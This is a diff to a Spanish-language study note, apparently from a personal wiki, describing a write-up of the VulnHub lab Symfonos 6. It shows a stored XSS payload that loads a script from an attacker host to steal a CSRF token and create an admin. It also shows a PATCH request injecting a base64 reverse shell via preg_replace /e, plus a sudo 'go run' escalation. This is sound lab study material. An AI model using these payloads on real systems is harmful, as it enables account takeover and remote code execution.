@@ -24,7 +24,7 @@ Máquina **Symfonos 6** de VulnHub (Linux, Media). Cadena **web → root** rica 
 
 ## Acceso — Flyspray XSS → CSRF admin
 
-> **Técnica:** [[MOC - XSS]] · [[XSS almacenado - robo de token CSRF]] · [[XSS + CSRF - creación de admin]]
+> **Técnica:** [[MOC - Cross-site scripting]] · [[XSS - almacenado]]
 >
 > 1. **Flyspray 1.0-rc4** XSS en Real Name: `"><script src="http://<ip>/xss.js"></script>`.
 > 2. `xss.js` lee `csrftoken` del admin y autoenvía un form a `index.php?do=admin&area=newuser` creando `hacker:12345678` en el grupo admin.
@@ -35,7 +35,7 @@ Máquina **Symfonos 6** de VulnHub (Linux, Media). Cadena **web → root** rica 
 
 ## RCE — API Go con preg_replace /e
 
-> **Técnica:** [[Gitea - lectura de código fuente]] · [[API REST - análisis de código a RCE]] · [[preg_replace /e - PHP code eval]] · [[JWT - autenticación en API]]
+> **Técnica:** [[Gitea - lectura de código fuente]] · [[API REST - análisis de código a RCE]] · [[CWE-94 - Improper Control of Generation of Code]] · [[JWT - matriz de referencia]]
 >
 > 1. En Gitea leo el código de la app `:5000` (Go/gin): ruta oculta `/ls2o4g/v1.0`. El blog PHP hace `preg_replace('/.*/e', $content, ...)` → el flag `/e` **evalúa PHP**.
 > 2. JWT: `POST /auth/login` (`achilles:...`) → token. `PATCH /posts/1` con `{"text":"system('...base64 revshell...')"}`.
@@ -55,7 +55,7 @@ Máquina **Symfonos 6** de VulnHub (Linux, Media). Cadena **web → root** rica 
 
 ## Qué me llevo
 
-- [ ] Técnicas que alimenta este box → [[XSS + CSRF - creación de admin]] · [[preg_replace /e - PHP code eval]] · [[Sudo - abuso de binario permitido (GTFOBins)]] (go) (`probado:` → fecha real **solo si lo corrí**, `contexto: vulnhub-symfonos6`)
+- [ ] Técnicas que alimenta este box → [[XSS - almacenado]] · [[CWE-94 - Improper Control of Generation of Code]] · [[Sudo - abuso de binario permitido (GTFOBins)]] (go) (`probado:` → fecha real **solo si lo corrí**, `contexto: vulnhub-symfonos6`)
 - [ ] Candidato a zettel: **XSS → robo de CSRF token → acción forzada** (crear admin) — cuando hay token anti-CSRF, el XSS lo lee del DOM y arma el form igual. Enlace naranja arriba. Hermano de [[@vulnhub-myexpense]] (XSS fuerza acción).
 - [ ] Candidato a zettel: **`preg_replace('/.../e', ...)`** — el modificador `/e` evalúa el reemplazo como PHP = RCE. Enlace naranja arriba.
 - [ ] Candidato a fila de matriz (`[[Sudo - abuso de binario permitido (GTFOBins)]]`): **`go run`** como vector de sudo.
